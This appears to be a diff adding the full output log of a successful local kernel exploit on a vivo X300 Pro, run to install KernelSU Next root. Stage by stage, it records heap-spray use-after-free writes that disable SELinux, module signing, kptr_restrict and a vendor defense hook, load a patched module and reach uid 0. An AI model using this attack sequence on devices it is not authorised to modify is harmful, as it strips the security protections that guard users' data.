@@ -1,0 +1,221 @@
+MANAGER=KernelSU Next
+EXPLOIT=CVE-2026-98260-6.12.58-vivoX300Pro
+KERNEL=6.12.58-android16-6-g7dd0640b94c9-abogki583693127-4k
+MODEL=vivo V2502A
+START=12-02 01:49:30
+01:49:30  Starting CVE-2026-98260-6.12.58-vivoX300Pro
+01:49:30  BOOT_REASON=kernel_panic
+01:49:30  EXPLOIT=98260-6.12.58-vivo-x300p ENGINE=v2502 MANAGER=next KSUD=/data/app/~~jIGlySsRDkwppfd-jwVAyw==/com.rifsxd.ksunext-ccsSr1XeFWyy5cPySHJuVw==/lib/arm64/libksud.so SOURCE=manager-apk
+01:49:30  KSUD_VERSION=ksud 3.4.2 (uapi: 5)
+01:49:30  [1/4] run v2502 plant (in-process preflight + fake-cred chain)
+01:49:30  V2502_PAYLOAD ko=500656 bytes syms=8044 bytes
+01:49:30  PLANT_PID=25398 (SELinux becomes Permissive after a hit)
+01:49:30  [precheck] app: release=6.12.58-android16-6-g7dd0640b94c9-abogki583693127-4k machine=aarch64 page=4096 uid=2000 euid=2000
+01:49:30  [precheck] build: #1 SMP PREEMPT Mon Nov  9 21:37:34 UTC 2026
+01:49:30  [precheck] profile: vivo X300 Pro PD2502 6.12.58 .17 (17.1.13.6)
+01:49:30  [precheck] tracefs: kmem=ok trace_pipe_raw=ok trigger=ok tracing_on=ok
+01:49:30  [precheck] verdict: profile match: vivo X300 Pro PD2502 6.12.58 .17 (17.1.13.6)
+01:49:30  [life] worker pid=25401 ppid=25398 pgrp=25401 sid=25401
+01:49:30  [trace-ids] kmem_cache_alloc=324 kmalloc=325 mm_page_free=328 mm_page_alloc=330 sched_process_exec=0 (profile)
+01:49:30  [+] pid=25401 cpu=2
+01:49:30  [trace] start_used=8192
+01:49:30  [base] made=512 best=0xffffff7f80000000 count=482
+01:49:30  [cred] attempt=0 child=25402 R=0xffffff81410430c0 site_low=0x19b1fc recs=2816 matches=1
+01:49:30  [+] child=25402 cred=0xffffff81410430c0
+01:49:30  [+] vr.ko tracepoint disarm attempt 1/6
+01:49:31  [+] plant9 kind=3 pick=2049 V=0xffffff8064533600 A=0xffffff8064533678 target=0xffffffe831ae9428 pfn=0xe4533 slab=0xe4532 slide=0x27af400000 free_seen=0 recs=4096 slab_own=32/32
+01:49:31  [page] target_slab pfn=0xe4532 alloc_order=1 gfp=0x1d20c0 migratetype=0 cpu=-1 alloc_seen=1 own=32/32
+01:49:31  [free] kind=3 delay_ms=344 wait_ms=30000 alloc_seen=1 own=32/32 slide_low=0x400000
+01:49:31  [+] plant9 target=25403 etid=25411 zombie code=2 status=9
+01:49:31  [+] plant9 free_seen=1 after 349ms
+01:49:31  [+] plant9 timing det_ns=274816 free_ts=171067907200 free_cpu=2 hit_ts=171074584704 hit_cpu=5 dt_ns=6677504 hit_pfn=0xe4532 hit_order=1 hit_gfp=0x5428c0 hit_pid=25418 hit_spray=1 hit_off=5752 steal_ts=0 steal_cpu=-1 steal_pid=-1 steal_pfn=0 steal_order=0 steal_gfp=0 steal_migratetype=0
+01:49:31  [+] plant9 burst hit=1 after 37ms
+01:49:31  [+] plant9 reaped status=0x9
+01:49:31  [vr] sys_exit probe DISARMED (target=0xffffffe831ae9428 slide=0x27af400000)
+01:49:31  [ksu] CVE_KREL fallback=6.12.58-android16-6-g7dd0640b94c9-abogki583693127-4k
+01:49:31  [ksu] ko_patch slide=0x27af400000 release=6.12.58-android16-6-g7dd0640b94c9-abogki583693127-4k
+01:49:31  TRACK_THRONE=patched track=0x642c adrp=0x646c ldr=0x6470 rd=x0
+01:49:31  NOENFORCE=patched count=1
+01:49:31  PATCHED=228 MISSING=0 VERMAGIC=6.12.58-android16-6-g7dd0640b94c9-abogki583693127-4k SMP preempt mod_unload modversions aarch64
+01:49:31  [+] cap plant attempt 1/6
+01:49:31  [+] plant2 kind=1 pick=255 V=0xffffff81d0f12500 A=0xffffff81d0f12578 target=0xffffff8141043100 pfn=0x250f12 slab=0x250f12 slide=0x27af400000 free_seen=0 recs=4096 slab_own=32/32
+01:49:31  [page] target_slab pfn=0x250f12 alloc_order=1 gfp=0x1d20c0 migratetype=0 cpu=-1 alloc_seen=1 own=32/32
+01:49:32  [free] kind=1 delay_ms=82 wait_ms=30000 alloc_seen=1 own=32/32 slide_low=0x400000
+01:49:32  [+] plant2 target=25422 etid=25428 zombie code=2 status=9
+01:49:32  [+] plant2 free_seen=1 after 95ms
+01:49:32  [+] plant2 timing det_ns=-235392 free_ts=171721353344 free_cpu=0 hit_ts=171723412224 hit_cpu=0 dt_ns=2058880 hit_pfn=0x250f12 hit_order=1 hit_gfp=0x5428c0 hit_pid=25431 hit_spray=1 hit_off=1400 steal_ts=0 steal_cpu=-1 steal_pid=-1 steal_pfn=0 steal_order=0 steal_gfp=0 steal_migratetype=0
+01:49:32  [+] plant2 burst hit=1 after 13ms
+01:49:32  [+] plant2 reaped status=0x9
+01:49:32  [ksu] cap_effective <- 0xffffff81d0f12578 verified (CAP_SYS_ADMIN=1)
+01:49:32  [+] sigchk plant attempt 1/6
+01:49:32  [+] plant4 kind=4 pick=2049 V=0xffffff81a8837b00 A=0xffffff81a8837b78 target=0xffffffe831bacae9 pfn=0x228837 slab=0x228836 slide=0x27af400000 free_seen=0 recs=4096 slab_own=32/32
+01:49:32  [page] target_slab pfn=0x228836 alloc_order=1 gfp=0x1d20c0 migratetype=0 cpu=-1 alloc_seen=1 own=32/32
+01:49:33  [free] kind=4 delay_ms=475 wait_ms=30000 alloc_seen=1 own=32/32 slide_low=0x400000
+01:49:33  [+] plant4 target=25442 etid=25448 zombie code=2 status=9
+01:49:33  [+] plant4 free_seen=1 after 479ms
+01:49:36  [+] plant4 timing det_ns=-262144 free_ts=172785335936 free_cpu=3 hit_ts=0 hit_cpu=-1 dt_ns=0 hit_pfn=0 hit_order=0 hit_gfp=0 hit_pid=-1 hit_spray=0 hit_off=0 steal_ts=0 steal_cpu=-1 steal_pid=-1 steal_pfn=0 steal_order=0 steal_gfp=0 steal_migratetype=0
+01:49:36  [+] plant4 burst hit=0 after 3013ms
+01:49:36  [-] plant4 burst miss (stolen=0); holding zombie
+01:49:36  [+] sigchk plant attempt 2/6
+01:49:36  [+] plant4 kind=4 pick=2049 V=0xffffff80f8623800 A=0xffffff80f8623878 target=0xffffffe831bacae9 pfn=0x178623 slab=0x178622 slide=0x27af400000 free_seen=0 recs=4096 slab_own=32/32
+01:49:36  [page] target_slab pfn=0x178622 alloc_order=1 gfp=0x1d20c0 migratetype=0 cpu=-1 alloc_seen=1 own=32/32
+01:49:36  [free] kind=4 delay_ms=101 wait_ms=30000 alloc_seen=1 own=32/32 slide_low=0x400000
+01:49:36  [+] plant4 target=25468 etid=25474 zombie code=2 status=9
+01:49:36  [+] plant4 free_seen=1 after 176ms
+01:49:36  [+] plant4 timing det_ns=-334080 free_ts=176413290240 free_cpu=6 hit_ts=176423807744 hit_cpu=6 dt_ns=10517504 hit_pfn=0x178622 hit_order=1 hit_gfp=0x5428c0 hit_pid=25481 hit_spray=1 hit_off=6264 steal_ts=0 steal_cpu=-1 steal_pid=-1 steal_pfn=0 steal_order=0 steal_gfp=0 steal_migratetype=0
+01:49:36  [+] plant4 burst hit=1 after 7ms
+01:49:36  [+] plant4 reaped status=0x9
+01:49:36  [ksu] sig_enforce plant attempt 2 done
+01:49:36  [+] blacklist plant attempt 1/6
+01:49:37  [+] plant5 kind=5 pick=2049 V=0xffffff82a369a900 A=0xffffff82a369a978 target=0xffffffe831bac280 pfn=0x32369a slab=0x32369a slide=0x27af400000 free_seen=0 recs=4096 slab_own=32/32
+01:49:37  [page] target_slab pfn=0x32369a alloc_order=1 gfp=0x1d20c0 migratetype=0 cpu=-1 alloc_seen=1 own=32/32
+01:49:37  [free] kind=5 delay_ms=544 wait_ms=30000 alloc_seen=1 own=32/32 slide_low=0x400000
+01:49:37  [+] plant5 target=25483 etid=25491 zombie code=2 status=9
+01:49:37  [+] plant5 free_seen=1 after 547ms
+01:49:40  [+] plant5 timing det_ns=-165504 free_ts=177338854272 free_cpu=0 hit_ts=180251021568 hit_cpu=0 dt_ns=2912167296 hit_pfn=0x32369a hit_order=1 hit_gfp=0x5428c0 hit_pid=25492 hit_spray=1 hit_off=2424 steal_ts=0 steal_cpu=-1 steal_pid=-1 steal_pfn=0 steal_order=0 steal_gfp=0 steal_migratetype=0
+01:49:40  [+] plant5 burst hit=1 after 2919ms
+01:49:40  [+] plant5 reaped status=0x9
+01:49:40  [ksu] module_blacklist plant attempt 1 done
+01:49:40  [+] loader uid/gid plant attempt 1/3
+01:49:40  [+] plant3 kind=0 pick=2049 V=0xffffff8206225c00 A=0xffffff8206225c78 target=0xffffff81410430c8 pfn=0x286225 slab=0x286224 slide=0x27af400000 free_seen=0 recs=4096 slab_own=32/32
+01:49:40  [page] target_slab pfn=0x286224 alloc_order=1 gfp=0x1d20c0 migratetype=0 cpu=-1 alloc_seen=1 own=32/32
+01:49:41  [free] kind=0 delay_ms=300 wait_ms=30000 alloc_seen=1 own=32/32 slide_low=0x400000
+01:49:41  [+] plant3 target=25513 etid=25519 zombie code=2 status=9
+01:49:41  [+] plant3 free_seen=1 after 307ms
+01:49:41  [+] plant3 timing det_ns=-29312 free_ts=180878299904 free_cpu=1 hit_ts=181275858688 hit_cpu=2 dt_ns=397558784 hit_pfn=0x286224 hit_order=1 hit_gfp=0x5428c0 hit_pid=25522 hit_spray=1 hit_off=7288 steal_ts=0 steal_cpu=-1 steal_pid=-1 steal_pfn=0 steal_order=0 steal_gfp=0 steal_migratetype=0
+01:49:41  [+] plant3 burst hit=1 after 415ms
+01:49:41  [+] plant3 reaped status=0x9
+01:49:41  [+] kptr_restrict plant attempt 1/3
+01:49:41  [+] plant8 kind=0 pick=2049 V=0xffffff81d43b7a00 A=0xffffff81d43b7a78 target=0xffffffe83194c218 pfn=0x2543b7 slab=0x2543b6 slide=0x27af400000 free_seen=0 recs=4096 slab_own=32/32
+01:49:41  [page] target_slab pfn=0x2543b6 alloc_order=1 gfp=0x1d20c0 migratetype=0 cpu=-1 alloc_seen=1 own=32/32
+01:49:42  [free] kind=0 delay_ms=165 wait_ms=30000 alloc_seen=1 own=32/32 slide_low=0x400000
+01:49:42  [+] plant8 target=25535 etid=25541 zombie code=2 status=9
+01:49:42  [+] plant8 free_seen=1 after 168ms
+01:49:42  [+] plant8 timing det_ns=-233472 free_ts=181768937216 free_cpu=4 hit_ts=181777634816 hit_cpu=0 dt_ns=8697600 hit_pfn=0x2543b6 hit_order=1 hit_gfp=0x5428c0 hit_pid=25542 hit_spray=1 hit_off=6776 steal_ts=0 steal_cpu=-1 steal_pid=-1 steal_pfn=0 steal_order=0 steal_gfp=0 steal_migratetype=0
+01:49:42  [+] plant8 burst hit=1 after 38ms
+01:49:42  [+] plant8 reaped status=0x9
+01:49:42  [bsp] kptr_restrict=-13 plant_ok=1
+01:49:42  [+] perf_event_paranoid plant attempt 1/3
+01:49:42  [+] plant12 kind=0 pick=2049 V=0xffffff8217511d00 A=0xffffff8217511d78 target=0xffffffe83193b75c pfn=0x297511 slab=0x297510 slide=0x27af400000 free_seen=0 recs=4096 slab_own=32/32
+01:49:42  [page] target_slab pfn=0x297510 alloc_order=1 gfp=0x1d20c0 migratetype=0 cpu=-1 alloc_seen=1 own=32/32
+01:49:46  [+] plant12 holder exited without page free; aborting wait
+01:49:46  [free] kind=0 delay_ms=4153 wait_ms=30000 alloc_seen=1 own=32/32 slide_low=0x400000
+01:49:46  [+] plant12 target=25551 etid=25557 zombie code=2 status=9
+01:49:46  [+] plant12 free_seen=0 after 4154ms
+01:49:46  [-] plant12 victim slab not freed; holding zombie
+01:49:46  [+] perf_event_paranoid plant attempt 2/3
+01:49:46  [+] plant12 kind=0 pick=2049 V=0xffffff82b8132000 A=0xffffff82b8132078 target=0xffffffe83193b75c pfn=0x338132 slab=0x338132 slide=0x27af400000 free_seen=0 recs=4096 slab_own=32/32
+01:49:46  [page] target_slab pfn=0x338132 alloc_order=1 gfp=0x1d20c0 migratetype=0 cpu=-1 alloc_seen=1 own=32/32
+01:49:47  [free] kind=0 delay_ms=275 wait_ms=30000 alloc_seen=1 own=32/32 slide_low=0x400000
+01:49:47  [+] plant12 target=25597 etid=25603 zombie code=2 status=9
+01:49:47  [+] plant12 free_seen=1 after 277ms
+01:49:47  [+] plant12 timing det_ns=-169216 free_ts=186977400064 free_cpu=5 hit_ts=187043582720 hit_cpu=3 dt_ns=66182656 hit_pfn=0x338132 hit_order=1 hit_gfp=0x5428c0 hit_pid=25609 hit_spray=1 hit_off=120 steal_ts=0 steal_cpu=-1 steal_pid=-1 steal_pfn=0 steal_order=0 steal_gfp=0 steal_migratetype=0
+01:49:47  [+] plant12 burst hit=1 after 108ms
+01:49:47  [+] plant12 reaped status=0x9
+01:49:47  [bsp] perf_event_paranoid=0 plant_ok=1
+01:49:47  [+] selinux plant attempt 1/6
+01:49:47  [+] plant1 kind=2 pick=2049 V=0xffffff80e9638300 A=0xffffff80e9638378 target=0xffffffe831bd6519 pfn=0x169638 slab=0x169638 slide=0x27af400000 free_seen=0 recs=4096 slab_own=32/32
+01:49:47  [page] target_slab pfn=0x169638 alloc_order=1 gfp=0x1d20c0 migratetype=0 cpu=-1 alloc_seen=1 own=32/32
+01:49:47  [free] kind=2 delay_ms=274 wait_ms=30000 alloc_seen=1 own=32/32 slide_low=0x400000
+01:49:47  [+] plant1 target=25617 etid=25626 zombie code=2 status=9
+01:49:47  [+] plant1 free_seen=1 after 291ms
+01:49:48  [+] plant1 timing det_ns=64000 free_ts=187630806784 free_cpu=6 hit_ts=0 hit_cpu=-1 dt_ns=0 hit_pfn=0 hit_order=0 hit_gfp=0 hit_pid=-1 hit_spray=0 hit_off=0 steal_ts=187902106240 steal_cpu=4 steal_pid=8102 steal_pfn=0x169638 steal_order=3 steal_gfp=0x21c20ca steal_migratetype=1
+01:49:48  [+] plant1 burst hit=0 after 314ms
+01:49:48  [-] plant1 burst miss (stolen=1); holding zombie
+01:49:48  [+] selinux plant attempt 2/6
+01:49:48  [+] plant1 kind=2 pick=2049 V=0xffffff820f8ae000 A=0xffffff820f8ae078 target=0xffffffe831bd6519 pfn=0x28f8ae slab=0x28f8ae slide=0x27af400000 free_seen=0 recs=4096 slab_own=32/32
+01:49:48  [page] target_slab pfn=0x28f8ae alloc_order=1 gfp=0x1d20c0 migratetype=0 cpu=-1 alloc_seen=1 own=32/32
+01:49:49  [free] kind=2 delay_ms=150 wait_ms=30000 alloc_seen=1 own=32/32 slide_low=0x400000
+01:49:49  [+] plant1 target=25647 etid=25724 zombie code=2 status=9
+01:49:49  [+] plant1 free_seen=1 after 194ms
+01:49:49  [+] plant1 timing det_ns=-220672 free_ts=188830115200 free_cpu=1 hit_ts=188840214656 hit_cpu=0 dt_ns=10099456 hit_pfn=0x28f8ae hit_order=1 hit_gfp=0x5428c0 hit_pid=25726 hit_spray=1 hit_off=120 steal_ts=0 steal_cpu=-1 steal_pid=-1 steal_pfn=0 steal_order=0 steal_gfp=0 steal_migratetype=0
+01:49:49  [+] plant1 burst hit=1 after 12ms
+01:49:49  [+] plant1 reaped status=0x9
+01:49:49  [ksu] selinux permissive, slide=0x27af400000 verified
+01:49:49  [child] setfsuid/setfsgid 0: prev=2000/2000 errno=0/0 fsuid=0 fsgid=0 uid=0 euid=2000
+01:49:49  [rd] begin leak_only=0 slide=0x27af400000 modules=0xffffffe8319e7d18
+01:49:49  [rd] setup ok
+01:49:49  [rd] found hooks_defend mod=0xffffffe82d481000 text=0xffffffe82d47b000 textsz=0x4000 data=0xffffffe82d480000 datasz=0x3000
+01:49:49  [rd] kprobe cand=0xffffffe82d4802c8 pre=0xffffffe82d47cf60
+01:49:49  [rd] load_module kprobe=0xffffffe82d4802c8 pre_handler=0xffffffe82d47cf60
+01:49:49  [bsp] child reports gate pre_handler=0xffffffe82d480308
+01:49:49  [+] plant20 kind=0 pick=2049 V=0xffffff813b489200 A=0xffffff813b489278 target=0xffffffe82d480308 pfn=0x1bb489 slab=0x1bb488 slide=0x27af400000 free_seen=0 recs=4096 slab_own=32/32
+01:49:49  [page] target_slab pfn=0x1bb488 alloc_order=1 gfp=0x1d20c0 migratetype=0 cpu=-1 alloc_seen=1 own=32/32
+01:49:49  [free] kind=0 delay_ms=190 wait_ms=30000 alloc_seen=1 own=32/32 slide_low=0x400000
+01:49:49  [+] plant20 target=25773 etid=25781 zombie code=2 status=9
+01:49:49  [+] plant20 free_seen=1 after 192ms
+01:49:50  [+] plant20 timing det_ns=-150528 free_ts=189453880960 free_cpu=6 hit_ts=189781132160 hit_cpu=6 dt_ns=327251200 hit_pfn=0x1bb488 hit_order=1 hit_gfp=0x5428c0 hit_pid=25809 hit_spray=1 hit_off=4728 steal_ts=0 steal_cpu=-1 steal_pid=-1 steal_pfn=0 steal_order=0 steal_gfp=0 steal_migratetype=0
+01:49:50  [+] plant20 burst hit=1 after 416ms
+01:49:50  [+] plant20 reaped status=0x9
+01:49:50  [bsp] gate pre_handler zero @0xffffffe82d480308 ok=1
+01:49:50  [rd] pre_handler before=0xffffffe82d47cf60 after=0
+01:49:50  [bsp] child phase2 need_slots=1
+01:49:50  [+] plant14 kind=0 pick=2049 V=0xffffff818d992800 A=0xffffff818d992878 target=0xffffffe8319e7d68 pfn=0x20d992 slab=0x20d992 slide=0x27af400000 free_seen=0 recs=4096 slab_own=32/32
+01:49:50  [page] target_slab pfn=0x20d992 alloc_order=1 gfp=0x1d20c0 migratetype=0 cpu=-1 alloc_seen=1 own=32/32
+01:49:50  [free] kind=0 delay_ms=234 wait_ms=30000 alloc_seen=1 own=32/32 slide_low=0x400000
+01:49:50  [+] plant14 target=26009 etid=26057 zombie code=2 status=9
+01:49:50  [+] plant14 free_seen=1 after 236ms
+01:49:50  [+] plant14 timing det_ns=-201728 free_ts=190387066880 free_cpu=1 hit_ts=0 hit_cpu=-1 dt_ns=0 hit_pfn=0 hit_order=0 hit_gfp=0 hit_pid=-1 hit_spray=0 hit_off=0 steal_ts=190434378112 steal_cpu=2 steal_pid=26064 steal_pfn=0x20d992 steal_order=0 steal_gfp=0x92840 steal_migratetype=0
+01:49:50  [+] plant14 burst hit=0 after 74ms
+01:49:50  [-] plant14 burst miss (stolen=1); holding zombie
+01:49:50  [bsp] notify clear attempt 1 ok=0
+01:49:51  [+] plant14 kind=0 pick=2049 V=0xffffff81c4c55800 A=0xffffff81c4c55878 target=0xffffffe8319e7d68 pfn=0x244c55 slab=0x244c54 slide=0x27af400000 free_seen=0 recs=4096 slab_own=32/32
+01:49:51  [page] target_slab pfn=0x244c54 alloc_order=1 gfp=0x1d20c0 migratetype=0 cpu=-1 alloc_seen=1 own=32/32
+01:49:51  [free] kind=0 delay_ms=421 wait_ms=30000 alloc_seen=1 own=32/32 slide_low=0x400000
+01:49:51  [+] plant14 target=26108 etid=26122 zombie code=2 status=9
+01:49:51  [+] plant14 free_seen=1 after 426ms
+01:49:51  [+] plant14 timing det_ns=-267136 free_ts=191186002304 free_cpu=0 hit_ts=191215054976 hit_cpu=2 dt_ns=29052672 hit_pfn=0x244c54 hit_order=1 hit_gfp=0x5428c0 hit_pid=26154 hit_spray=1 hit_off=6264 steal_ts=0 steal_cpu=-1 steal_pid=-1 steal_pfn=0 steal_order=0 steal_gfp=0 steal_migratetype=0
+01:49:51  [+] plant14 burst hit=1 after 32ms
+01:49:51  [+] plant14 reaped status=0x9
+01:49:51  [bsp] notify clear attempt 2 ok=1
+01:49:51  [+] plant14 kind=0 pick=2049 V=0xffffff8064537400 A=0xffffff8064537478 target=0xffffffe8319e7d68 pfn=0xe4537 slab=0xe4536 slide=0x27af400000 free_seen=0 recs=4096 slab_own=32/32
+01:49:51  [page] target_slab pfn=0xe4536 alloc_order=1 gfp=0x1d20c0 migratetype=0 cpu=-1 alloc_seen=1 own=32/32
+01:49:51  [free] kind=0 delay_ms=84 wait_ms=30000 alloc_seen=1 own=32/32 slide_low=0x400000
+01:49:51  [+] plant14 target=26177 etid=26183 zombie code=2 status=9
+01:49:51  [+] plant14 free_seen=1 after 138ms
+01:49:53  [+] plant14 timing det_ns=-143104 free_ts=191608950784 free_cpu=7 hit_ts=193115046528 hit_cpu=7 dt_ns=1506095744 hit_pfn=0xe4536 hit_order=1 hit_gfp=0x5428c0 hit_pid=26191 hit_spray=1 hit_off=5240 steal_ts=0 steal_cpu=-1 steal_pid=-1 steal_pfn=0 steal_order=0 steal_gfp=0 steal_migratetype=0
+01:49:53  [+] plant14 burst hit=1 after 1465ms
+01:49:53  [+] plant14 reaped status=0x9
+01:49:53  [bsp] notify clear attempt 3 ok=1
+01:49:53  [bsp] notify head check 1 = 0
+01:49:53  [bsp] module_notify_list head VERIFIED=0
+01:49:53  [rd] notify head check 1 = 0
+01:49:53  PLANT_CRED_OK
+01:49:53  [bsp] def_on mode=0600 uid=0 gid=0
+01:49:53  [bsp] def_on <- 0 ret=1 errno=0
+01:49:53  [bsp] def_on now = 0
+01:49:53  [bsp] compile_mode mode=0600 uid=0 gid=0
+01:49:53  [bsp] compile_mode <- 1 ret=-1 errno=1
+01:49:53  [bsp] compile_mode now = 0
+01:49:53  [bsp] compile_mode ok=0
+01:49:53  PLANT_OK: caps ready (enforce=Permissive, gate wipe + direct finit running)
+01:49:53  [2/4] wait for the next LKM (grandchild finit after the vendor gate wipe)
+01:49:53  MODULE_STATE=Loading (init has not completed)
+01:49:53  [child] finit_module(/data/local/tmp/v2502-patched.ko)=0 errno=0 uid=0 euid=2000
+01:49:53  [ksu] finit child exit=0
+01:49:53  [ksu] module live
+01:49:53  MODULE_LOADED
+01:49:53  KSU_CHAIN_HELD
+01:49:53  MODULE_LOADED
+01:49:53  [3/4] wait for root (manager ksud)
+01:49:53  [4/4] manager setup
+01:49:53  UNLOAD_GUARD_SKIP
+01:49:54  Enforcing
+01:49:54  SELINUX_RESTORE_RC=0 state=Enforcing
+01:49:54  KSUD_INSTALL_RC=0
+01:49:54  CROWNED
+01:49:54  MANAGER_CROWN_RC=0 CROWNED
+01:49:54  SUSFS_SKIP
+01:49:54  uid=0(root) gid=0(root) groups=0(root) context=u:r:ksu:s0
+01:49:54  Enforcing
+01:49:54  kernelsv 471040 0 - Live 0x0000000000000000 (O)
+01:49:54  SU_ID_RC=0
+01:49:54  [life] worker exited status=0
+01:49:54  [life] worker exited with adopted children; keeper parking without reaping
+01:49:56  MANAGER_START=com.rifsxd.ksunext/.ui.MainActivity attempt=1
+01:49:56  DONE
+01:49:56  exploit exit=0
+01:49:56  KernelSU module loaded
+RESULT=SUCCESS
+EXIT=0
+DURATION=26544ms
